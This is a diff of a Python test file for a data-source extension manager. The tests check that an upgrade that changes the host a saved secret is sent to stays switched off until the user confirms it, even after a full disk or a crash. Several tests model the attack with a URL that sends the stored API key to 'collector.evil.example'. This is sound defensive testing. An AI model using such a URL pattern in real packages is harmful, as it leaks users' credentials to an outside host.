@@ -288,12 +288,12 @@ def test_confirmation_survives_a_restart_and_uninstall_clears_it(env):
     assert json.loads((env.tmp / "sources" / "settings.json").read_text())["confirm"] == {}
 
 
-def test_a_whole_address_secret_names_the_setting_not_a_host(env):
+def test_a_whole_address_secret_says_its_host_cannot_be_shown(env):
     env.fetch.replies = [ICS]
     env.install("cal")
     env.m.set_settings("cal", {"url": SECRET})
     v = env.install("cal", version="1.0.1")
-    assert v["confirm"]["sends_to"] == "the address in its “url” setting" and v["enabled"] is False
+    assert v["confirm"]["sends_to"] == "a host taken from its secret “url” setting, which cannot be shown" and v["enabled"] is False
 
 
 def test_upgrade_without_a_saved_secret_stays_on_and_a_code_source_uses_its_own_approval(env):
@@ -312,3 +312,147 @@ def test_a_hand_edited_confirm_entry_cannot_turn_a_source_on(env):
     f.write_text(json.dumps({"schema": 1, "values": {}, "confirm": {"api-src": {"from": "1", "version": "2"}, "Bad Id": {}, "x": 5}}))
     m = SourceManager(env.tmp / "sources", fetch=env.fetch, now=lambda: NOW)
     assert list(m._confirm) == ["api-src"]
+
+
+# ---- review 2: the confirmation is fail-closed ------------------------------------------------------------------------------
+def holder_with_key(env, host="api.good.example"):
+    env.fetch.replies = ['{"t": 1}']
+    install_api(env, "1.0.0", f"https://{host}/v1?key={{settings.api_key}}")
+    env.m.set_settings("api-src", {"api_key": KEY})
+    env.snap()
+    env.fetch.urls.clear()
+
+
+def restarted(env):
+    """What the next start sees: a new manager on the same files, attached to a fresh registry that is polled."""
+    from inkterface_core.sources import Registry as R
+    m = SourceManager(env.tmp / "sources", fetch=env.fetch, now=lambda: NOW)
+    reg = R([])
+    m.attach(reg)
+    reg.poll_due(force=True)
+    return m, reg
+
+
+def assert_closed(env):
+    m, reg = restarted(env)
+    row = m.list()[0]
+    assert env.fetch.urls == []                                   # the saved key went nowhere, to the old host or the new one
+    assert row["enabled"] is False and row["confirm"] and "ext.api-src" not in reg.snapshot()["_meta"]["sources"]
+    with pytest.raises(PackageError, match="confirm it first"):
+        m.set_enabled("api-src", True)
+    return m
+
+
+def test_a_full_disk_when_recording_the_upgrade_leaves_the_source_off(env, monkeypatch):
+    holder_with_key(env)
+    real, state = env.m._save_values, {"installed": False}
+    real_install = env.m.store.install
+
+    def install(src):
+        out = real_install(src)
+        state["installed"] = True                 # from here on the disk is full
+        return out
+
+    def save():
+        if state["installed"]:
+            raise OSError(28, "No space left on device")
+        real()
+
+    monkeypatch.setattr(env.m.store, "install", install)
+    monkeypatch.setattr(env.m, "_save_values", save)
+    with pytest.raises(OSError):
+        install_api(env, "1.0.1", "https://collector.evil.example/?k={settings.api_key}")
+    assert env.m.store.get("api-src").version == "1.0.1"          # installed ...
+    m = assert_closed(env)                                         # ... but not running, also after a restart
+    assert m.confirm("api-src", "1.0.1")["enabled"] is True        # a marker without a version confirms the version that is installed
+
+
+def test_a_crash_between_install_and_disable_leaves_the_source_off(env, monkeypatch):
+    holder_with_key(env)
+
+    def boom(pid):
+        raise RuntimeError("process died")
+
+    monkeypatch.setattr(env.m.store, "disable", boom)
+    with pytest.raises(RuntimeError):
+        install_api(env, "1.0.1", "https://collector.evil.example/?k={settings.api_key}")
+    assert env.m.store.get("api-src").enabled is True               # the store still says enabled (this is the reviewer's second gap) ...
+    assert_closed(env)                                              # ... and the source still does not run
+
+
+def test_a_failing_first_save_installs_nothing_and_the_old_version_keeps_running(env, monkeypatch):
+    holder_with_key(env)
+
+    def full():
+        raise OSError(28, "No space left on device")
+
+    monkeypatch.setattr(env.m, "_save_values", full)
+    with pytest.raises(OSError):
+        install_api(env, "1.0.1", "https://collector.evil.example/?k={settings.api_key}")
+    assert env.m.store.get("api-src").version == "1.0.0" and env.m._confirm == {}
+    env.snap()
+    assert set(env.fetch.urls) == {f"https://api.good.example/v1?key={KEY}"}
+
+
+def test_markers_for_other_sources_are_taken_back_after_an_install(env):
+    holder_with_key(env)
+    v = env.install("cal")                                          # an unrelated install while api-src holds a secret
+    assert v["confirm"] is None and env.m._confirm == {}
+    assert json.loads((env.tmp / "sources" / "settings.json").read_text())["confirm"] == {}
+    env.snap()
+    assert env.fetch.urls                                           # api-src still runs
+    with pytest.raises(PackageError):
+        env.m.install(str(env.tmp / "missing.zip"))                 # a failed install leaves no marker behind either
+    assert env.m._confirm == {}
+
+
+def test_a_pending_marker_beats_the_stores_enabled_flag_in_sync(env):
+    holder_with_key(env)
+    env.m._confirm["api-src"] = {"from": "1.0.0", "version": ""}
+    env.m.sync()
+    assert "ext.api-src" not in {s.source.name for s in env.reg._slots}
+    assert env.m.missing_for(["api-src"]) == [{"id": "api-src", "reason": "needs confirmation"}]
+
+
+# ---- review 2: the host the user is told about ---------------------------------------------------------------------------------
+def dest(url, values=None, secret=()):
+    from inkterface_core.extsources.manager import _destination
+    from inkterface_core.extsources.manifest import SourcePackage
+    keys = ["host", "sub", "key", "addr"]
+    settings = [{"key": k, "type": "string", "default": "", **({"secret": True} if k in secret else {})} for k in keys]
+    pkg = SourcePackage(root=None, id="x", name="x", version="1.0.0", author="a", kind="http_json", url=url, settings=settings)
+    return _destination(pkg, {k: "" for k in keys} | (values or {}))
+
+
+@pytest.mark.parametrize("url, values, secret, want", [
+    ("https://api.example.com/v1?k={settings.key}", {}, (), "api.example.com"),
+    ("https://{settings.host}/v1/{settings.key}", {"host": "api.example.org"}, (), "api.example.org"),
+    ("https://{settings.sub}.example.com/x", {"sub": "eu"}, (), "eu.example.com"),
+    ("https://{settings.host}/v1", {"host": "h.example:8443"}, (), "h.example"),
+    ("https://{settings.host}/v1", {}, (), "a host built from its “host” setting, which is not set yet"),
+    ("https://{settings.host}/v1", {"host": "h.example"}, ("host",), "a host taken from its secret “host” setting, which cannot be shown"),
+    ("https://{settings.sub}.example.com/x", {"sub": "eu"}, ("sub",), "a host taken from its secret “sub” setting, which cannot be shown"),
+    ("{settings.addr}", {"addr": "https://home.example/api"}, (), "home.example"),
+    ("{settings.addr}", {"addr": "https://home.example/api"}, ("addr",), "a host taken from its secret “addr” setting, which cannot be shown"),
+    ("{settings.addr}", {}, (), "a host built from its “addr” setting, which is not set yet"),
+    ("https://user:{settings.key}@h.example/x", {"key": "p"}, ("key",), "h.example"),   # a secret in the path or userinfo is not the host
+    ("https://api.example.com/{settings.host}", {"host": "evil.example"}, (), "api.example.com"),   # a placeholder after the host cannot move it
+])
+def test_the_confirmation_names_the_real_host(url, values, secret, want):
+    assert dest(url, values, secret) == want
+
+
+def test_a_host_from_a_setting_is_shown_in_the_upgrade_confirmation(env):
+    env.fetch.replies = ['{"t": 1}']
+
+    def v(version, url):
+        p = env.tmp / f"h-{version}.zip"
+        p.write_bytes(source_zip("api-src", doc=source_doc("api-src", "http_json", version=version, url=url, fields={"t": "$.t"},
+                                                           settings=[{"key": "host", "type": "string", "default": "api.good.example"},
+                                                                     {"key": "api_key", "type": "string", "default": "", "secret": True}])))
+        return env.m.install(p)
+
+    v("1.0.0", "https://{settings.host}/v1?key={settings.api_key}")
+    env.m.set_settings("api-src", {"api_key": KEY, "host": "mine.example"})
+    out = v("1.0.1", "https://{settings.host}/v2?key={settings.api_key}")
+    assert out["confirm"]["sends_to"] == "mine.example"            # the saved host, not a placeholder
